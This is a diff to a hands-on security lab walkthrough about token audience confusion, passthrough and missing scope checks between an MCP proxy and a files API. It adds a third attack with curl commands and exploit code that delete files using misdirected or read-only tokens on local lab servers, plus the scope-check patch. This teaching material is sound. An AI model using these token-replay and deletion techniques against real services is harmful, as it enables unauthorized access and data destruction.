@@ -12,13 +12,15 @@
 
 `vulnerable/servers.py` runs two HTTP services: `files-mcp` (the MCP proxy, class `Proxy`) and
 `files-api` (the upstream, class `Upstream`). Both call `tokens.verify()`, which checks only the
-HMAC signature and `exp`. **Neither checks `aud`** (who the token was minted for). On top of
+HMAC signature and `exp`. **Neither checks `aud`** (who the token was minted for), and the
+upstream never checks `scope` (what the token allows). On top of
 that, `Proxy.do_POST` forwards the client's bearer token unchanged to `files-api`
 (`headers={"Authorization": "Bearer " + tok}  # VULN: passthrough`). The result is two holes:
 (1) a token Alice gave to a *different* MCP server (`notes-mcp`) is accepted by `files-mcp`, and
 (2) because `files-api` must accept whatever tokens the proxy forwards, a token meant for
 `files-mcp` also works directly against `files-api`, including `DELETE`, which the proxy never
-exposes. A valid signature proves the IdP issued the token; it says nothing about *where* the
+exposes. And (3) because `files-api` ignores `scope`, even a correctly audienced, read-only
+token can `DELETE`. A valid signature proves the IdP issued the token; it says nothing about *where* the
 token is meant to be used.
 
 ## 2. Background you need
@@ -43,6 +45,7 @@ and the pitfall box at the end of §5.3.
 
   attacker with a notes-mcp token ──T(aud=notes-mcp)──► files-mcp ──T──► files-api  → Alice's files
   attacker with a leaked files-mcp token ─────────────T(aud=files-mcp)──► files-api  → DELETE f1
+  attacker with files-mcp's own read-only T2 ──T(aud=files-api, scope=files:read)──► files-api  → DELETE f2
 ```
 
 ## 3. Step-by-step walkthrough
@@ -56,15 +59,18 @@ Real output:
 ```
 attack 1 (notes-mcp token at files-mcp): {"jsonrpc": "2.0", "id": 1, "result": {"content": [{"type": "text", "text": "[{\"id\": \"f1\", \"owner\": \"alice\", \"name\": \"salaries.xlsx\"}, {\"id\": \"f2
 attack 2 (files-mcp token directly at files-api, DELETE): 200
-EXPLOIT SUCCEEDED: audience confusion through the proxy; proxy bypass: direct upstream DELETE with the MCP server's token
+attack 3 (files-mcp's scope=files:read upstream token, DELETE): 200
+EXPLOIT SUCCEEDED: audience confusion through the proxy; proxy bypass: direct upstream DELETE with the MCP server's token; scope ignored: DELETE with a files:read token
 attack 1 (notes-mcp token at files-mcp): {"http_error": 401}
 attack 2 (files-mcp token directly at files-api, DELETE): 401
-EXPLOIT FAILED: every hop rejected tokens not minted for it
+attack 3 (files-mcp's scope=files:read upstream token, DELETE): 403
+EXPLOIT FAILED: every hop rejected tokens not minted for it, and files-api enforced scope
 TEST PASS
 ```
-**What it means:** the first three lines are the exploit against the vulnerable pair
-(ports 22222/22223); both attacks work. The next three are the same exploit against the patched
-pair (22224/22225); both are rejected with `401`. Now reproduce each attack by hand so you see
+**What it means:** the first four lines are the exploit against the vulnerable pair
+(ports 22222/22223); all three attacks work. The next four are the same exploit against the
+patched pair (22224/22225): attacks 1 and 2 get `401` (wrong audience), attack 3 gets `403`
+(right audience and client, but `files:read` can't delete). Now reproduce each attack by hand so you see
 what is going on.
 
 ### Step 2 — Start the vulnerable servers
@@ -89,7 +95,7 @@ echo "$T" | cut -d. -f2 | python3 -c 'import sys,base64;s=sys.stdin.read().strip
 ```
 Real output:
 ```
-eyJhbGciOiAiSFMyNTYiLCAidHlwIjogIkpXVCJ9.eyJpc3MiOiJpZHAiLCJzdWIiOiJhbGljZSIsImF1ZCI6Im5vdGVzLW1jcCIsImF6cCI6Im5vdGVzLW1jcCIsInNjb3BlIjoiZmlsZXM6cmVhZCIsImV4cCI6MTc5ODA2MDgyMn0.jzzKZi1zSl__ODzB9on2I_bsySI8CMpqAkKhCXvFmj0
+eyJhbGciOiAi...(header).eyJpc3MiOiJp...(payload).jzzK...(signature)   <- shortened here; yours prints in full
 {"iss":"idp","sub":"alice","aud":"notes-mcp","azp":"notes-mcp","scope":"files:read","exp":1798060822}
 ```
 **What it means:** a JWT is three base64url parts, `header.payload.signature`. The second
@@ -153,6 +159,20 @@ Real output:
 the upstream trusted every IdP-signed token, so anybody holding the proxy's token can do
 everything the upstream allows, with none of the proxy's logging or limits.
 
+The vulnerable upstream also ignores `scope`. Take a token shaped exactly like the downscoped
+upstream token the patched proxy will use later (`aud=files-api`, `azp=files-mcp`,
+`scope=files:read`) and delete the other file:
+```bash
+R=$(curl -s "http://127.0.0.1:22223/idp/issue?sub=alice&aud=files-api&client=files-mcp&scope=files:read" \
+     | python3 -c 'import json,sys;print(json.load(sys.stdin)["access_token"])')
+curl -s -X DELETE http://127.0.0.1:22223/files/f2 -H "Authorization: Bearer $R" -w ' HTTP %{http_code}\n'
+```
+Real output:
+```
+{"deleted": "f2"} HTTP 200
+```
+That's attack 3. "Read-only" written in a claim that nobody reads protects nothing.
+
 **Why it has to be this way in the vulnerable design:** because the proxy *forwards* tokens
 with `aud=files-mcp`, `files-api` cannot reject them without breaking the proxy. Passthrough
 forces the upstream to accept tokens that were never meant for it.
@@ -215,6 +235,39 @@ refused. The second shows the `azp` check: a token with the right audience but o
 `mcp-host` (Alice's MCP client, not `files-mcp`) is also refused, because only clients in
 `ALLOWED_UPSTREAM_CLIENTS = {"files-mcp"}` may call the API.
 
+Attack 3: the downscoped T2 that `exchange_for_upstream()` mints (`aud=files-api`,
+`azp=files-mcp`, `scope=files:read`). It passes the audience and client checks, so it can
+list, but `DELETE` now hits the scope check. For contrast, a token from the same client with
+`scope=files:delete` can delete but can't list:
+```bash
+python3 patched/servers.py 22224 22225 &
+P=$!
+T2=$(iss "sub=alice&aud=files-api&client=files-mcp&scope=files:read")
+curl -s http://127.0.0.1:22225/files -H "Authorization: Bearer $T2" -w ' HTTP %{http_code}\n'
+curl -s -i -X DELETE http://127.0.0.1:22225/files/f2 -H "Authorization: Bearer $T2"; echo
+W=$(iss "sub=alice&aud=files-api&client=files-mcp&scope=files:delete")
+curl -s http://127.0.0.1:22225/files -H "Authorization: Bearer $W" -w ' HTTP %{http_code}\n'
+curl -s -X DELETE http://127.0.0.1:22225/files/f2 -H "Authorization: Bearer $W" -w ' HTTP %{http_code}\n'
+kill $P
+```
+Real output (Date header removed):
+```
+[{"id": "f1", "owner": "alice", "name": "salaries.xlsx"}, {"id": "f2", "owner": "alice", "name": "roadmap.md"}] HTTP 200
+HTTP/1.0 403 Forbidden
+Server: BaseHTTP/0.6 Python/3.13.18
+WWW-Authenticate: Bearer error="insufficient_scope", scope="files:delete files:write"
+Content-Type: application/json
+Content-Length: 78
+
+{"error": "insufficient_scope", "required_any_of": "files:delete files:write"}
+
+{"error": "insufficient_scope", "required_any_of": "files:read"} HTTP 403
+{"deleted": "f2"} HTTP 200
+```
+**What it means:** `403` (not `401`) is the right answer: the token is valid, it just doesn't
+grant this action. The `WWW-Authenticate` header tells a real client which scope it would need
+(RFC 6750 §3.1). Each method has its own requirement, so a delete-only token can't read either.
+
 ```
  PATCHED
   host ──T1(aud=files-mcp)──► files-mcp  check aud == "files-mcp"
@@ -223,6 +276,7 @@ refused. The second shows the `azp` check: a token with the right audience but o
                               files-api ◄── T2(aud=files-api, azp=files-mcp, act=files-mcp,
                                                scope=files:read, exp=+300s)
                               check aud == "files-api" and azp ∈ {"files-mcp"}
+                              check scope: GET needs files:read; DELETE needs files:write|files:delete
 ```
 
 ## 4. The exploit, explained line by line
@@ -262,16 +316,29 @@ if code == 200:
 method the proxy never exposes.
 
 ```python
+read_only = issue("files-api", client="files-mcp", scope="files:read")
+req = urllib.request.Request(upstream + "/files/f2", method="DELETE", headers={"Authorization": "Bearer " + read_only})
+...
+if code3 == 200:
+    wins.append("scope ignored: DELETE with a files:read token")
+```
+**Attack 3.** Uses a token with exactly the claims `exchange_for_upstream()` puts in T2: right
+audience, right client, read-only scope. It models files-mcp's own upstream token leaking, or
+files-mcp itself being compromised. Only a scope check can stop it. It targets `f2` because
+attack 2 already removed `f1` on the vulnerable server.
+
+```python
 if wins:
     print("EXPLOIT SUCCEEDED:", "; ".join(wins)); sys.exit(0)
 print("EXPLOIT FAILED: every hop rejected tokens not minted for it"); sys.exit(1)
 ```
-Either attack is enough to count as success. The patch has to stop both.
+Any attack is enough to count as success. The patch has to stop all three.
 
 ## 5. The fix, explained
 
 ```diff
 +ALLOWED_UPSTREAM_CLIENTS = {"files-mcp"}
++REQUIRED_SCOPES = {"GET": {"files:read"}, "DELETE": {"files:write", "files:delete"}}  # any one of
 +MCP_RESOURCE = "files-mcp"
 
  class Upstream(Base):
@@ -284,6 +351,23 @@ Either attack is enough to count as success. The patch has to stop both.
 +        if c.get("aud") != "files-api" or c.get("azp") not in ALLOWED_UPSTREAM_CLIENTS:
 +            return None                                  # PATCH: audience + authorized party
 +        return c
++
++    def require_scope(self, c) -> bool:
++        granted = set(str(c.get("scope", "")).split())
++        if granted & REQUIRED_SCOPES.get(self.command, set()):
++            return True
++        ...  # 403 + WWW-Authenticate: Bearer error="insufficient_scope", scope="..."
++        return False
++
+     def do_GET(self):
+         ...
++        if not self.require_scope(c):                    # PATCH: scope checked on GET too
++            return
+         ...
+     def do_DELETE(self):
+         ...
++        if not self.require_scope(c):                    # PATCH: files:read can't delete
++            return
 
 +def exchange_for_upstream(client_claims: dict) -> str:
 +    return tokens.mint({"iss": "idp", "sub": client_claims["sub"], "aud": "files-api", "azp": "files-mcp",
@@ -316,6 +400,7 @@ Why each change closes a hole:
 | Proxy stops forwarding T1 and uses `exchange_for_upstream()` | Removes the reason the upstream had to accept proxy-audience tokens. |
 | Upstream checks `aud == "files-api"` | Attack 2: a leaked proxy token can't be replayed at the API. |
 | Upstream checks `azp ∈ {"files-mcp"}` | Even an `aud=files-api` token is only accepted from the known caller, so the upstream knows which client is in front of it. |
+| Upstream checks `scope` on every method (`REQUIRED_SCOPES`) | Attack 3: T2 says `files:read`, so `DELETE` gets `403 insufficient_scope`. The proxy's "read-only" promise now holds even if T2 leaks or files-mcp is compromised. |
 | T2 carries `act={"sub":"files-mcp"}` and a 5-minute `exp` | Attribution ("files-mcp acted for alice") and a short replay window. |
 
 `exchange_for_upstream()` is a stand-in: in production it's an RFC 8693 request to the IdP,
@@ -323,19 +408,8 @@ authenticated with `files-mcp`'s own client credentials. The lab mints locally t
 stdlib-only.
 
 **What it still does NOT cover:**
-- **Scope is not enforced at the upstream.** `Upstream.do_DELETE` only checks `aud`/`azp`
-  and ownership, never `scope`. A T2 minted by `exchange_for_upstream()` (scope `files:read`)
-  can still delete. Real check from this lab:
-  ```bash
-  T2=$(cd patched && python3 -c 'import servers;print(servers.exchange_for_upstream({"sub":"alice"}))')
-  curl -s -X DELETE http://127.0.0.1:22225/files/f2 -H "Authorization: Bearer $T2" -w ' HTTP %{http_code}\n'
-  ```
-  ```
-  {"deleted": "f2"} HTTP 200
-  ```
-  So LAB.md's line "even the MCP server can't delete" is true of the *scope written in the
-  token*, but the API doesn't act on it. A full fix adds `"files:delete" in c["scope"].split()`
-  to `do_DELETE` (try it as an exercise).
+- Scope is enforced per HTTP method, not per file or per field. A finer policy (for example
+  "only files you created through this client") needs resource-level authorization too.
 - A malicious `files-mcp` operator can still read anything `files:read` allows for any user who
   connects.
 - Bearer tokens are still replayable within their audience and TTL. Sender-constrain them with
@@ -353,10 +427,12 @@ Real output:
 ```
 attack 1 (notes-mcp token at files-mcp): {"jsonrpc": "2.0", "id": 1, "result": {"content": [{"type": "text", "text": "[{\"id\": \"f1\", \"owner\": \"alice\", \"name\": \"salaries.xlsx\"}, {\"id\": \"f2
 attack 2 (files-mcp token directly at files-api, DELETE): 200
-EXPLOIT SUCCEEDED: audience confusion through the proxy; proxy bypass: direct upstream DELETE with the MCP server's token
+attack 3 (files-mcp's scope=files:read upstream token, DELETE): 200
+EXPLOIT SUCCEEDED: audience confusion through the proxy; proxy bypass: direct upstream DELETE with the MCP server's token; scope ignored: DELETE with a files:read token
 attack 1 (notes-mcp token at files-mcp): {"http_error": 401}
 attack 2 (files-mcp token directly at files-api, DELETE): 401
-EXPLOIT FAILED: every hop rejected tokens not minted for it
+attack 3 (files-mcp's scope=files:read upstream token, DELETE): 403
+EXPLOIT FAILED: every hop rejected tokens not minted for it, and files-api enforced scope
 TEST PASS
 ```
 `test.sh` requires `EXPLOIT SUCCEEDED` + exit 0 on the vulnerable pair and `EXPLOIT FAILED` +
@@ -370,6 +446,8 @@ exit 1 on the patched pair. A crash counts as a failure, not as "exploit failed"
 | `curl: (7) Failed to connect` right after starting | The server hadn't finished binding. | `sleep 1` and retry. |
 | Your patch makes the benign check fail (`functional regression`) | You check `aud` at the proxy but still forward T1, so the upstream (now checking `aud=files-api`) rejects it. | Exchange for T2 before calling upstream. |
 | Attack 1 fixed, attack 2 still `200` | You only patched the proxy. | Every resource server checks its own `aud` (the hint in LAB.md). |
+| Attacks 1 and 2 fixed, attack 3 still `200` | `do_DELETE` checks `aud`/`azp` but not `scope`. | Call the scope check in every handler, keyed on the method. |
+| Legit `list_files` now fails with `upstream 403` | You required `files:write` on GET, or `exchange_for_upstream` mints a scope that isn't `files:read`. | GET needs `files:read`; T2 must carry it. |
 | Upstream rejects T2 | `azp` in `exchange_for_upstream` isn't in `ALLOWED_UPSTREAM_CLIENTS`, or `aud` typo. | Make them match exactly: `"files-mcp"` / `"files-api"`. |
 | Second manual run shows only `f2` | You deleted `f1` earlier in the same server process. | Restart the server; state is in memory. |
 | Decoding the JWT gives `Incorrect padding` | base64url drops `=` padding. | Add `"=" * (-len(s) % 4)` as shown in Step 3. |
@@ -400,7 +478,7 @@ refused, so the API only serves requests that came through `files-mcp`'s policy.
 
 That the token was issued for this service (`aud`), that the caller is the party it was issued
 to (bearer tokens can be replayed; you need DPoP/mTLS), and that it grants this specific action
-(`scope`, which this lab's upstream still doesn't check for DELETE).
+(`scope`, which the vulnerable upstream ignores entirely, so a `files:read` token could delete).
 </details>
 
 <details><summary>5. What should a resource server log when it rejects a token for wrong audience, and why alert on it?</summary>
